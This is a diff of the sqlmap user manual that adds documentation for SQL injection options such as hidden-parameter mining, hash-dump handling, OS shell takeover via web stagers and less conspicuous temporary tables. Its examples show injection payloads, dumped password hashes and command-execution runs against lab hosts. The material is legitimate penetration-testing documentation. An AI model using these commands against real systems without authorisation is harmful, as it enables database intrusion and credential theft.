-In case that user wants to automatically set up answers for questions, even if `--batch` is used, using this option he can do it by providing any part of question together with answer after an equal sign. Also, answers for different question can be split with delimiter character `,`.
+In case the user wants to automatically set up answers for questions, even if `--batch` is used, using this option they can do it by providing any part of question together with answer after an equal sign. Also, answers for different questions can be split with delimiter character `,`.
 
 Example against a MySQL target:
 
@@ -2287,7 +2889,7 @@ d level (1) and risk (1)? [Y/n] N
 
 Option: `--base64`
 
-In case that the target web application is using Base64 encoding to store data inside specific parameters (e.g. Base64 encoded JSON dictionary), user can declare it with option `--base64` and thus instruct sqlmap to properly test the underlying values.
+In case that the target web application is using Base64 encoding to store data inside specific parameters (e.g. Base64 encoded JSON dictionary), the user can declare it with option `--base64` and thus instruct sqlmap to properly test the underlying values.
 
 Example usage (Note: `Base64('{"id": 1}') == 'eyJpZCI6IDF9'`):
 
@@ -2306,8 +2908,24 @@ Host: localhost
 Cache-control: no-cache
 Accept-encoding: gzip,deflate
 Accept: */*
-User-agent: sqlmap/1.4.4.3#dev (http://sqlmap.org)
+User-agent: sqlmap/1.4.4.3#dev (https://sqlmap.org)
 Connection: close
+[...]
+```
+
+### Use URL and filename safe Base64 alphabet
+
+Switch: `--base64-safe`
+
+Some web applications don't use the standard Base64 alphabet, but rather its "URL and filename safe" variant (RFC 4648), where characters `+` and `/` are replaced with `-` and `_`, and where trailing padding characters `=` are usually omitted (e.g. JWT-like tokens, values used inside URL paths, etc.). In such cases you can use this switch together with option `--base64`, and sqlmap will encode all its payloads that way (i.e. with `-` and `_`, without the padding). Without option `--base64` this switch doesn't do anything.
+
+Example usage:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=MQ&altchars=-_" --data="base64=true" -p id --base64=id --base64-safe --batch --flush-session --technique=B -v 3
+[...]
+[xx:xx:50] [INFO] heuristic (basic) test shows that GET parameter 'id' might be SQL injectable (possible DBMS: 'SQLite')
+[xx:xx:50] [PAYLOAD] MSdsQmtWTGU8JyI-KXRDS0RtRw
 [...]
 ```
 
@@ -2319,7 +2937,7 @@ If you want sqlmap to run as a batch tool, without any user's interaction  when 
 
 ### Binary content retrieval
 
-Option `--binary-fields`
+Option: `--binary-fields`
 
 In case of binary content retrieval, like in example of tables having column(s) with stored binary values (e.g. column `password` with binary stored password hash values), it is possible to use option `--binary-fields` for (extra) proper handling by sqlmap. All those fields (i.e. table columns) are then retrieved and represented in their hexadecimal representation, so afterwards they could be properly processed with other tools (e.g. `john`).
 
@@ -2327,13 +2945,25 @@ In case of binary content retrieval, like in example of tables having column(s) 
 
 Option: `--charset`
 
-During boolean-based blind and time-based blind SQL injection cases, user can force the usage of custom charset to speed-up the data retrieval process. For example, in case of dumping message digest values (e.g. SHA1), by using (e.g.) `--charset="0123456789abcdef"` expected number of requests is around 30% less than in regular run.
+During boolean-based blind and time-based blind SQL injection cases, user can force the usage of custom charset to speed-up the data retrieval process. For example, in case of dumping message digest values (e.g. SHA1), by using (e.g.) `--charset="0123456789abcdef"` the expected number of requests is around 30% less than in regular run.
+
+### Check Internet connection before assessing the target
+
+Switch: `--check-internet`
+
+In case of long runs (e.g. multiple targets with option `-m`, or over a flaky VPN/proxy connection) it is good to know that the testing is not failing just because your own Internet connection went down. By using this switch, sqlmap will check the Internet connection (by requesting `http://www.google.com/generate_204` and expecting the HTTP code 204) before assessing each target. If the check fails, it will retry it (number of tries is the same as for option `--retries`, i.e. 3 by default) with a short pause in between, and if the connection is still not there it will abort with the message to check your Internet connection and rerun.
+
+For example:
+
+```
+$ python sqlmap.py -m targets.txt --batch --check-internet
+```
 
 ### Crawl the website starting from the target URL
 
 Option: `--crawl`
 
-sqlmap can collect potentially vulnerable links by collecting them (crawling) starting from the target location. Using this option user can set a depth (distance from a starting location) below which sqlmap won't go in collecting phase, as the process is being done recursively as long as there are new links to be visited.
+sqlmap can collect potentially vulnerable links by collecting them (crawling) starting from the target location. Using this option the user can set a depth (distance from a starting location) below which sqlmap won't go in collecting phase, as the process is being done recursively as long as there are new links to be visited.
 
 Example run against a MySQL target:
 
@@ -2349,7 +2979,7 @@ $ python sqlmap.py -u "http://192.168.21.128/sqlmap/mysql/" --batch --crawl=3
 [...]
 ```
 
-Option `--crawl-exclude`
+Option: `--crawl-exclude`
 
 With this option you can exclude pages from crawling by providing a regular expression. For example, if you want to skip all pages that have the keyword `logout` in their paths, you can use `--crawl-exclude=logout`.
 
@@ -2357,19 +2987,41 @@ With this option you can exclude pages from crawling by providing a regular expr
 
 Option: `--csv-del`
 
-When data being dumped is stored into the CSV format (`--dump-format=CSV`), entries have to be separated with a "separation value" (default is `,`). In case that user wants to override its default value he can use this option (e.g. `--csv-del=";"`).
+When data being dumped is stored into the CSV format (`--dump-format=CSV`), entries have to be separated with a "separation value" (default is `,`). In case the user wants to override its default value they can use this option (e.g. `--csv-del=";"`).
 
 ### DBMS authentication credentials
 
 Option: `--dbms-cred`
 
-In some cases user will be warned that some operations failed because of lack of current DBMS user privileges and that he could try to use this option. In those cases, if he provides `admin` user credentials to sqlmap by using this option, sqlmap will try to rerun the problematic part with specialized "run as" mechanisms (e.g. `OPENROWSET` on Microsoft SQL Server) using those credentials.
+In some cases the user will be warned that some operations failed because of lack of current DBMS user privileges and that they could try to use this option. In those cases, if he provides `admin` user credentials to sqlmap by using this option, sqlmap will try to rerun the problematic part with specialized "run as" mechanisms (e.g. `OPENROWSET` on Microsoft SQL Server) using those credentials.
 
 ### Format of dumped data
 
 Option: `--dump-format`
 
 sqlmap supports four different types of formatting when storing dumped table data into the corresponding file inside an output directory: `CSV`, `HTML`, `SQLITE` and `JSONL`. Default one is `CSV`, where each table row is stored into a textual file line by line, and where each entry is separated with a comma character `,` (or one provided with option `--csv-del`). In case of `HTML`, output is being stored into a HTML file, where each row is represented with a row inside a formatted table. In case of `SQLITE`, output is being stored into a SQLITE database, where original table content is replicated into the corresponding table having a same name. In case of `JSONL`, output is being stored into a [JSON Lines](https://jsonlines.org/) file, where each table row is written as one self-contained JSON object per line (convenient for streaming into other tooling).
+
+### Store dumped data to a custom file
+
+Option: `--dump-file`
+
+By default, sqlmap stores each dumped table into its own file inside the output directory (e.g. `<output directory>/<target>/dump/<database>/<table>.csv`). In case you want the dumped data to be stored somewhere else (e.g. directly in your working directory or in a location watched by some other tool), you can provide the custom file path with this option. The format of the stored data is still the one set by option `--dump-format`, regardless of the file extension you choose.
+
+If the file already exists, its previous content is first backed up (e.g. to `users.csv.1`, `users.csv.2`, etc.), the same way as sqlmap does with its regular dump files. It's best to use this option when dumping a single table, as when dumping multiple tables each of them would end up in the same file (with the previous one backed up). This option is ignored in case of `--dump-format=SQLITE`.
+
+Example against a SQLite target:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" --batch --flush-session --technique=U -T users --dump --dump-file=users.csv
+[...]
+[xx:xx:06] [INFO] table 'SQLite_masterdb.users' dumped to CSV file 'users.csv'
+[...]
+$ head -4 users.csv
+id,name,surname
+1,luther,blisset
+2,fluffy,bunny
+3,wu,ming
+```
 
 ### Force character encoding used for data retrieval
 
@@ -2439,7 +3091,7 @@ As you are already familiar with the concept of a session file from the descript
 
 Switch: `--hex`
 
-In lost of cases retrieval of non-ASCII data requires special needs. One solution for that problem is usage of DBMS hex function(s). Turned on by this switch, data is encoded to it's hexadecimal form before being retrieved and afterwards unencoded to it's original form.
+In a lot of cases, retrieval of non-ASCII data requires special needs. One solution for that problem is usage of DBMS hex function(s). Turned on by this switch, data is encoded to its hexadecimal form before being retrieved and afterwards decoded to its original form.
 
 Example against a PostgreSQL target:
 
@@ -2461,6 +3113,35 @@ eric: ":vtj:506f737467726553514c20382e332e39206f6e20693438362d70632d6c696e75782d
 hp</b> on line <b>35</b>'
 [xx:xx:15] [INFO] retrieved: PostgreSQL 8.3.9 on i486-pc-linux-gnu, compiled by 
 GCC gcc-4.3.real (Debian 4.3.2-1.1) 4.3.2
+[...]
+```
+
+### Mine for hidden GET parameters
+
+Switch: `--mine-params`
+
+Quite often the web application processes parameters that are not visible anywhere (e.g. leftover debug parameters like `id`, `debug` or `query` that are not linked from any page). Such parameters can't be tested if you don't know about them. With this switch, sqlmap will try to find such hidden GET parameters before the regular testing, by sending candidate names from the file `data/txt/common-params.txt` (in batches, to keep the number of requests low) and looking at the responses. A candidate is considered found if its (random) value gets reflected in the response, or if its mere presence changes the response beyond the target's usual dynamics.
+
+Found parameters are then added (with value `1`) to the regular SQL injection testing. Parameters that turn an otherwise fine request into a server error (HTTP code 5xx) are not added, as they would spoil the testing of the other parameters, but you are told about them, so you can test them separately with option `-p`. Currently only GET parameters are supported (i.e. the switch is skipped when `--data` or a different HTTP method is used).
+
+Example against a target with no parameters in the provided URL:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/" --mine-params --batch --flush-session --technique=B
+[...]
+[xx:xx:18] [INFO] mining for hidden GET parameters (239 candidate name(s))
+[xx:xx:18] [INFO] found hidden parameter 'query' (reflected)
+[xx:xx:18] [INFO] found hidden parameter 'id' (reflected)
+[xx:xx:18] [WARNING] skipping parameter(s) that break the original request when changed (you can test them with option '-p'): 'query'
+[xx:xx:18] [INFO] adding 1 discovered parameter(s) to the test scope: 'id'
+[...]
+sqlmap identified the following injection point(s) with a total of 209 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: id=1 AND 2427=2427
+---
 [...]
 ```
 
@@ -2508,9 +3189,9 @@ ers (0x80040E14)
 
 ### Preprocess (request)
 
-Option `--preprocess`
+Option: `--preprocess`
 
-Using this option it is possible to use a preprocessing script for (HTTP) request data prior being sent to the target (e.g. to fine-tune the request). For example, a preprocessing script that appends the dummy parameter value `&foo=bar` to POST body:
+Using this option it is possible to use a preprocessing script for (HTTP) request data prior to being sent to the target (e.g. to fine-tune the request). For example, a preprocessing script that appends the dummy parameter value `&foo=bar` to POST body:
 
 ```
 #!/usr/bin/env python
@@ -2522,15 +3203,29 @@ def preprocess(req):
 
 ### Postprocess (response)
 
-Option `--postprocess`
+Option: `--postprocess`
 
-Using this option it is possible to use a postprocessing script for (HTTP) response data prior being used by the sqlmap detection engine (e.g. to decode data or to remove junk). For example, postprocessing script that transforms all lowercase characters to uppercase could be:
+Using this option it is possible to use a postprocessing script for (HTTP) response data prior to being used by the sqlmap detection engine (e.g. to decode data or to remove junk). For example, a postprocessing script that transforms all lowercase characters to uppercase could be:
 
 ```
 #!/usr/bin/env python
 
 def postprocess(page, headers=None, code=None):
     return page.upper() if page else page, headers, code
+```
+
+### Redump entries having unknown characters
+
+Switch: `--repair`
+
+During blind SQL injection data retrieval (especially when using multiple threads over an unstable connection) it can happen that sqlmap is not able to properly retrieve some character(s). Those are then marked with the unknown character marker `?` and stored like that into the session file, so in all further runs the same (damaged) values are being resumed.
+
+By using this switch, sqlmap will not resume such stored values (i.e. the ones containing the character `?`), but it will retrieve them again from the target. Hence, if you notice question marks in your dumped data where they shouldn't be, you can just rerun the same command with `--repair` (no need for flushing of the whole session with `--flush-session`).
+
+For example:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" --batch -T users --dump --repair
 ```
 
 ### Store run results to a JSON file
@@ -2545,15 +3240,91 @@ Option: `--save`
 
 It is possible to save the command line options to a configuration INI file. The generated file can then be edited and passed to sqlmap with the `-c` option as explained above.
 
+### Disable escaping of DBMS identifiers
+
+Switch: `--unsafe-naming`
+
+sqlmap automatically escapes (quotes) database, table and column names when those are reserved keywords or contain special characters, using the appropriate DBMS syntax (e.g. `` `user` `` on MySQL, `"user"` on PostgreSQL, `"USER"` on Oracle or `[user]` on Microsoft SQL Server). Also, on Microsoft SQL Server and Sybase it automatically prepends the default schema `dbo` to table names. In rare cases this automatism can do more harm than good (e.g. when the target filters quoting characters, or when the identifier has to be used exactly as you provided it). Using this switch, all identifiers are used "as is", without any escaping.
+
+For example:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" --batch -T user --dump --unsafe-naming
+```
+
+### Run with a time limit
+
+Option: `--time-limit`
+
+In case you want to be sure that sqlmap won't run longer than some given amount of time (e.g. in scheduled scans or CI pipelines), you can set the time limit in seconds with this option (e.g. `--time-limit=3600` for one hour). Once the time is up, sqlmap stops right where it is and lets you know about it. As everything retrieved up to that point is kept in the session file, you can continue later by simply rerunning the same command (without the option, or with a new limit).
+
+For example:
+
+```
+$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" --batch --dump-all --time-limit=3600
+```
+
+### Prefix used for temporary tables
+
+Option: `--table-prefix`
+
+For some of the takeover functionalities (e.g. `--os-cmd`, `--os-shell`, `--file-read`), sqlmap creates support tables on the back-end DBMS for temporary storage of the command output and of the file content. By default their names start with `sqlmap` (i.e. `sqlmapoutput` and `sqlmapfile`), which is obviously not too discreet and could also clash with tables used by some other sqlmap run against the same database. Using this option you can set a different prefix (e.g. `--table-prefix=tmp` will result in tables `tmpoutput` and `tmpfile`).
+
+For example:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" --batch --os-cmd=id --table-prefix=tmp
+```
+
+### Skip heuristic checks
+
+Switch: `--skip-heuristics`
+
+Before the actual SQL injection tests, sqlmap runs a set of quick heuristic checks against each parameter (e.g. `heuristic (basic) test shows that GET parameter 'id' might be SQL injectable`, including the hints for XSS, file inclusion and NoSQL injection) and, later on, heuristic checks for guessing of the back-end DBMS. In some cases (e.g. when the target or a protection in front of it reacts badly to those "weird" requests) you may want to skip them, and this is what this switch is for.
+
+Keep in mind that the results of those heuristics are used further on. For example, without them sqlmap won't ask you whether to skip test payloads specific for other DBMSes, so the number of requests will typically be higher. For the same reason, this switch can't be used together with switch `--smart` (which tests only parameters with positive heuristics).
+
+Example against a SQLite target:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" --batch --flush-session --skip-heuristics
+[...]
+[xx:xx:09] [INFO] testing if the target URL content is stable
+[xx:xx:09] [INFO] target URL content is stable
+[xx:xx:09] [INFO] testing if GET parameter 'id' is dynamic
+[xx:xx:10] [INFO] GET parameter 'id' appears to be dynamic
+[xx:xx:10] [INFO] testing for SQL injection on GET parameter 'id'
+[xx:xx:10] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[xx:xx:10] [INFO] GET parameter 'id' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable (with --string="luther")
+[xx:xx:10] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[xx:xx:10] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[xx:xx:10] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[...]
+```
+
 ### Update sqlmap
 
 Switch: `--update`
 
 Using this option you can update the tool to the latest development version directly from the [Git repository](https://github.com/sqlmapproject/sqlmap.git). You obviously need Internet access. 
 
-If, for any reason, this operation fails, run `git pull` from your sqlmap working copy. It will perform the exact same operation of switch `--update`. If you are running sqlmap on Windows, you can use the [SmartGit](http://www.syntevo.com/smartgit/index.html) client. 
+If, for any reason, this operation fails, run `git pull` from your sqlmap working copy. It will perform the exact same operation of switch `--update`. If you are running sqlmap on Windows, you can use the [SmartGit](https://www.syntevo.com/smartgit/index.html) client. 
 
-This is strongly recommended **before** reporting any bug to the [mailing lists](http://www.sqlmap.org/#ml).
+This is strongly recommended **before** reporting any bug to the [mailing lists](https://www.sqlmap.org/#ml).
+
+### Web server document root directory
+
+Option: `--web-root`
+
+When sqlmap has to use a web backdoor for command execution (e.g. `--os-shell` against a MySQL target where stacked queries are not available, as explained in the OS takeover chapter), it needs to know the web server's document root directory, where it can upload the web file stager. By default it tries to find it out by itself (e.g. from full paths disclosed in error messages), and if that fails it asks you to choose between common locations, custom location(s), a directory list file or a brute force search.
+
+If you already know the document root, you can provide it with this option (e.g. `--web-root="/var/www"`) and sqlmap will use it right away, skipping the guessing (and the question). It will also try the subdirectory corresponding to the target URL's path (e.g. `/var/www/sqlmap/mysql/` for `http://192.168.30.7/sqlmap/mysql/get_int.php`), followed by some other usual locations.
+
+For example:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/sqlmap/mysql/get_int.php?id=1" --os-shell --web-root="/var/www"
+```
 
 ## Miscellaneous
 
@@ -2563,7 +3334,7 @@ Option: `-z`
 
 It could become tedious to type all desired options and switches, especially for those that are used most often (e.g. `--batch --random-agent --ignore-proxy --technique=BEU`). There is a simpler and much shorter way how to deal with that problem. In sqlmap it's called "mnemonics".
 
-Each option and switch can be written in a shorter mnemonic form using option `-z`, separated with a comma character (`,`), where mnemonics represent only the first arbitrarily chosen part of the original name. There is no strict mapping of options and switches to their respective shortened counterparts. Only required condition is that there is no other option nor switch that has a same prefix as the desired one.
+Each option and switch can be written in a shorter mnemonic form using option `-z`, separated with a comma character (`,`), where mnemonics represent only the first arbitrarily chosen part of the original name. There is no strict mapping of options and switches to their respective shortened counterparts. The only required condition is that there is no other option or switch that has the same prefix as the desired one.
 
 Example:
 
@@ -2603,7 +3374,7 @@ This option runs a host operating-system command (or commands) the moment a SQL 
 
 Switch: `--beep`
 
-In case that user uses switch `--beep` he'll be warned with a beep sound immediately when SQL injection is found. This is especially useful when there is a large bulk list (option `-m`) of target URLs to be tested.
+In case the user uses switch `--beep` he'll be warned with a beep sound immediately when SQL injection is found. This is especially useful when there is a large bulk list (option `-m`) of target URLs to be tested.
 
 ### Cleanup the DBMS from sqlmap specific UDF(s) and table(s)
 
@@ -2620,39 +3391,57 @@ sqlmap in some special cases requires independent installation of extra 3rd part
 ```
 $ python sqlmap.py --dependencies
 [...]
-[xx:xx:28] [WARNING] sqlmap requires 'python-kinterbasdb' third-party library in
- order to directly connect to the DBMS Firebird. Download from http://kinterbasd
-b.sourceforge.net/
 [xx:xx:28] [WARNING] sqlmap requires 'python-pymssql' third-party library in ord
-er to directly connect to the DBMS Sybase. Download from http://pymssql.sourcefo
-rge.net/
-[xx:xx:28] [WARNING] sqlmap requires 'python pymysql' third-party library in ord
-er to directly connect to the DBMS MySQL. Download from https://github.com/peteh
-unt/PyMySQL/
-[xx:xx:28] [WARNING] sqlmap requires 'python cx_Oracle' third-party library in o
-rder to directly connect to the DBMS Oracle. Download from http://cx-oracle.sour
-ceforge.net/
-[xx:xx:28] [WARNING] sqlmap requires 'python-psycopg2' third-party library in or
-der to directly connect to the DBMS PostgreSQL. Download from http://initd.org/p
-sycopg/
-[xx:xx:28] [WARNING] sqlmap requires 'python ibm-db' third-party library in orde
-r to directly connect to the DBMS IBM DB2. Download from http://code.google.com/
-p/ibm-db/
-[xx:xx:28] [WARNING] sqlmap requires 'python jaydebeapi & python-jpype' third-pa
-rty library in order to directly connect to the DBMS HSQLDB. Download from https
-://pypi.python.org/pypi/JayDeBeApi/ & http://jpype.sourceforge.net/
+er to directly connect to the DBMS 'Microsoft SQL Server'. Download from 'https:
+//github.com/pymssql/pymssql'
+[xx:xx:28] [WARNING] sqlmap requires 'python-oracledb' third-party library in or
+der to directly connect to the DBMS 'Oracle'. Download from 'https://oracle.gith
+ub.io/python-oracledb/'
 [xx:xx:28] [WARNING] sqlmap requires 'python-pyodbc' third-party library in orde
-r to directly connect to the DBMS Microsoft Access. Download from http://pyodbc.
-googlecode.com/
+r to directly connect to the DBMS 'Microsoft Access'. Download from 'https://git
+hub.com/mkleehammer/pyodbc'
+[xx:xx:28] [WARNING] sqlmap requires 'python3-firebirdsql' third-party library i
+n order to directly connect to the DBMS 'Firebird'. Download from 'https://githu
+b.com/nakagami/pyfirebirdsql/'
 [xx:xx:28] [WARNING] sqlmap requires 'python-pymssql' third-party library in ord
-er to directly connect to the DBMS Microsoft SQL Server. Download from http://py
-mssql.sourceforge.net/
-[xx:xx:28] [WARNING] sqlmap requires 'python-ntlm' third-party library if you pl
-an to attack a web application behind NTLM authentication. Download from http://
-code.google.com/p/python-ntlm/
-[xx:xx:28] [WARNING] sqlmap requires 'websocket-client' third-party library if y
-ou plan to attack a web application using WebSocket. Download from https://pypi.
-python.org/pypi/websocket-client/
+er to directly connect to the DBMS 'Sybase'. Download from 'https://github.com/p
+ymssql/pymssql'
+[xx:xx:28] [WARNING] sqlmap requires 'python ibm-db' third-party library in orde
+r to directly connect to the DBMS 'IBM DB2'. Download from 'https://github.com/i
+bmdb/python-ibmdb'
+[xx:xx:28] [WARNING] sqlmap requires 'python jaydebeapi & python-jpype' third-pa
+rty library in order to directly connect to the DBMS 'HSQLDB'. Download from 'ht
+tps://pypi.org/project/JayDeBeApi/ & https://github.com/jpype-project/jpype'
+[xx:xx:28] [WARNING] sqlmap requires 'python ibm-db' third-party library in orde
+r to directly connect to the DBMS 'Informix'. Download from 'https://github.com/
+ibmdb/python-ibmdb'
+[xx:xx:28] [WARNING] sqlmap requires 'pymonetdb' third-party library in order to
+ directly connect to the DBMS 'MonetDB'. Download from 'https://github.com/gijze
+laerr/pymonetdb'
+[xx:xx:28] [WARNING] sqlmap requires 'pydrda' third-party library in order to di
+rectly connect to the DBMS 'Apache Derby'. Download from 'https://github.com/nak
+agami/pydrda/'
+[xx:xx:28] [WARNING] sqlmap requires 'vertica-python' third-party library in ord
+er to directly connect to the DBMS 'Vertica'. Download from 'https://github.com/
+vertica/vertica-python'
+[xx:xx:28] [WARNING] sqlmap requires 'presto-python-client' third-party library 
+in order to directly connect to the DBMS 'Presto'. Download from 'https://github
+.com/prestodb/presto-python-client'
+[xx:xx:28] [WARNING] sqlmap requires 'mimerpy' third-party library in order to d
+irectly connect to the DBMS 'MimerSQL'. Download from 'https://github.com/mimers
+ql/MimerPy'
+[xx:xx:28] [WARNING] sqlmap requires 'clickhouse_connect' third-party library in
+ order to directly connect to the DBMS 'ClickHouse'. Download from 'https://gith
+ub.com/ClickHouse/clickhouse-connect'
+[xx:xx:28] [WARNING] sqlmap requires 'CUBRID-Python' third-party library in orde
+r to directly connect to the DBMS 'Cubrid'. Download from 'https://github.com/CU
+BRID/cubrid-python'
+[xx:xx:28] [WARNING] sqlmap requires 'python jaydebeapi & python-jpype' third-pa
+rty library in order to directly connect to the DBMS 'InterSystems Cache'. Downl
+oad from 'https://pypi.org/project/JayDeBeApi/ & https://github.com/jpype-projec
+t/jpype'
+[xx:xx:28] [WARNING] sqlmap requires 'python-impacket' third-party library for o
+ut-of-band takeover feature. Download from 'https://github.com/fortra/impacket'
 ```
 
 ### Disable console output coloring
@@ -2661,11 +3450,91 @@ Switch: `--disable-coloring`
 
 sqlmap by default uses coloring while writing to console. In case of undesired effects (e.g. console appearance of uninterpreted ANSI coloring codes like `\x01\x1b[0;32m\x02[INFO]`) you can disable console output coloring by using this switch.
 
-### Use Google dork results from specified page number
+### Disable hash analysis on table dumps
+
+Switch: `--disable-hashing`
+
+Each time a table is dumped, sqlmap goes through the retrieved values looking for something that resembles password hashes. If found, it asks whether you want to store them to a temporary file for further processing with other tools and whether you want to crack them via a dictionary-based attack, which (in `--batch` mode too, as that is the default answer) starts the cracking with the default dictionary. Example of a regular dump:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" -T creds --dump --technique=U --stop 3 --batch
+[...]
+[xx:xx:04] [INFO] recognized possible password hashes in column 'password_hash'
+do you want to store hashes to a temporary file for further processing with other tools? [y/N] N
+do you want to crack them via a dictionary-based attack? [Y/n/q] Y
+[xx:xx:04] [INFO] using hash method 'md5_generic_passwd'
+[...]
+```
+
+That is helpful most of the time, but if you are dumping lots of tables (e.g. with `--dump-all`), the hashes are of no interest to you, or you just don't want to spend time (and CPU) on cracking, you can skip the whole analysis by using this switch:
+
+```
+$ python sqlmap.py -u "http://192.168.30.7/?id=1" -T creds --dump --technique=U --stop 3 --disable-hashing --batch
+[...]
+[xx:xx:04] [INFO] fetching entries for table 'creds'
+[xx:xx:04] [INFO] retrieved: 'db3a16990a0008a3b04707fdef6584a0','1'
+[xx:xx:04] [INFO] retrieved: '4db967ce67b15e7fb84c266a76684729','2'
+[xx:xx:04] [INFO] retrieved: 'f5a2950eaa10f9e99896800eacbe8275','3'
+Database: <current>
+Table: creds
+[3 entries]
++---------+----------------------------------+
+| user_id | password_hash                    |
++---------+----------------------------------+
+| 1       | db3a16990a0008a3b04707fdef6584a0 |
+| 2       | 4db967ce67b15e7fb84c266a76684729 |
+| 3       | f5a2950eaa10f9e99896800eacbe8275 |
++---------+----------------------------------+
+[...]
+```
+
+Note that this switch affects only table dumps (including the ones done through `--graphql`). Cracking of DBMS users password hashes retrieved with `--passwords` is not affected by it.
+
+### Disable logging to a file
+
+Switch: `--no-logging`
+
+Besides printing to the console, sqlmap by default writes all the retrieved data (e.g. banner, enumerated databases and tables, dumped entries) to a text file `log` inside the target's output directory (e.g. `$HOME/.local/share/sqlmap/output/www.target.com/log`), so you can look at it later. In case you don't want this data left lying on the disk (e.g. it is sensitive and the console output is all you need), you can disable writing to that file by using this switch.
+
+Keep in mind that other files are still stored as usual, like the session file `session.sqlite`, `target.txt` and CSV files of dumped tables.
+
+### Use dork results from specified page number
 
 Option: `--gpage`
 
-Default sqlmap behavior with option `-g` is to do a Google search and use the first 100 resulting URLs for further SQL injection testing. However, in combination with this option you can specify with this option (`--gpage`) a page other than the first one to retrieve target URLs from. 
+Default sqlmap behavior with option `-g` is to use the links from the first search engine result page for further SQL injection testing. However, in combination with this option you can specify a page other than the first one to retrieve target URLs from (e.g. `--gpage=3`).
+
+### Location of CSV results file in multiple targets mode
+
+Option: `--results-file`
+
+When sqlmap runs against multiple targets (e.g. a bulk file with option `-m`, search engine results with option `-g`, proxy log with option `-l`, a request file containing more than one request, crawling with option `--crawl`, `--forms` or targets piped through the standard input), it keeps a summary of all found injection points in a CSV file, one row per vulnerable parameter (columns: `Target URL`, `Place`, `Parameter`, `Technique(s)` and `Note(s)`). By default this file is stored inside the output directory, with a name containing the date and time of the run (e.g. `results-12032026_0906pm.csv`).
+
+With this option you can choose a different location (e.g. to have it next to your list of targets). If the file already exists, the new results are appended to it, so you can reuse the same file over multiple runs. In case of a single target this option is ignored.
+
+Example:
+
+```
+$ python sqlmap.py -m targets.txt --results-file=results.csv --technique=BU --batch
+[...]
+[xx:xx:34] [INFO] parsing multiple targets list from 'targets.txt'
+[xx:xx:34] [INFO] found a total of 2 targets
+[1/2] URL:
+GET http://192.168.30.7/?id=1
+do you want to test this URL? [Y/n/q]
+> Y
+[xx:xx:34] [INFO] testing URL 'http://192.168.30.7/?id=1'
+[xx:xx:34] [INFO] flushing session file
+[xx:xx:34] [INFO] using 'results.csv' as the CSV results file in multiple targets mode
+[...]
+[xx:xx:34] [INFO] you can find results of scanning in multiple targets mode inside the CSV file 'results.csv'
+
+$ cat results.csv
+Target URL,Place,Parameter,Technique(s),Note(s)
+http://192.168.30.7/?id=1,GET,id,BU,
+```
+
+Note that findings of the non-SQL injection techniques (e.g. `--nosql`, `--ssti`) are not (yet) written to this file and are reported on the console only.
 
 ### Use HTTP parameter pollution
 
@@ -2677,15 +3546,15 @@ HTTP parameter pollution (HPP) is a method for bypassing WAF/IPS protection mech
 
 Switch: `--skip-waf`
 
-By default, sqlmap automatically sends inside one of starting requests a dummy parameter value containing a deliberately "suspicious" SQL injection payload (e.g. `...&foobar=AND 1=1 UNION ALL SELECT 1,2,3,table_name FROM information_schema.tables WHERE 2>1`). If target responds differently than for the original request, there is a high possibility that it's under some kind of protection.
+By default, sqlmap automatically sends inside one of the starting requests a dummy parameter value containing a deliberately "suspicious" SQL injection payload (e.g. `...&foobar=AND 1=1 UNION ALL SELECT 1,2,3,table_name FROM information_schema.tables WHERE 2>1`). If the target responds differently than for the original request, there is a high possibility that it's under some kind of protection.
 
-sqlmap will automatically try to identify backend WAF/IPS protection (if any) so user could do appropriate steps (e.g. use tamper scripts with `--tamper`). Currently around 80 different products are supported (Airlock, Barracuda WAF, etc.) In case of any problems, user can disable this whole mechanism by providing switch `--skip-waf`.
+sqlmap will automatically try to identify backend WAF/IPS protection (if any) so the user could do appropriate steps (e.g. use tamper scripts with `--tamper`). Currently around 80 different products are supported (Airlock, Barracuda WAF, etc.) In case of any problems, user can disable this whole mechanism by providing switch `--skip-waf`.
 
 ### Imitate smartphone
 
 Switch: `--mobile`
 
-Sometimes web servers expose different interfaces toward mobile phones than to desktop computers. In such cases you can enforce usage of one of predetermined smartphone HTTP User-Agent header values. By using this switch, sqlmap will ask you to pick one of popular smartphones which it will imitate in current run.
+Sometimes web servers expose different interfaces toward mobile phones than to desktop computers. In such cases you can enforce usage of one of predetermined smartphone HTTP User-Agent header values. By using this switch, sqlmap will ask you to pick one of popular smartphones which it will imitate in the current run.
 
 Example run:
 
@@ -2710,11 +3579,23 @@ Switch: `--offline`
 
 By using switch `--offline` sqlmap will use only previous session data in data enumeration. This basically means that there will be zero connection attempts during such run.
 
+### Adjust options for unstable connections
+
+Switch: `--unstable`
+
+In case of a slow or flaky connection to the target (e.g. a congested VPN, mobile link or Tor), requests tend to time out, responses get lost and time-based results become unreliable. Instead of tuning several options one by one, you can use this switch, which doubles the default values of option `--timeout` (from 30 to 60 seconds), option `--retries` (from 3 to 6) and option `--time-sec` (from 5 to 10 seconds). Values you set explicitly are kept as they are (e.g. `--unstable --timeout=45`).
+
+Additionally, in case of UNION query SQL injection it makes sqlmap retrieve the query output entry by entry, rather than all at once in a single response, so a lost or broken response costs much less.
+
+```
+$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" --unstable --dump -T users
+```
+
 ### Safely remove all content from data directory
 
-Switch `--purge`
+Switch: `--purge`
 
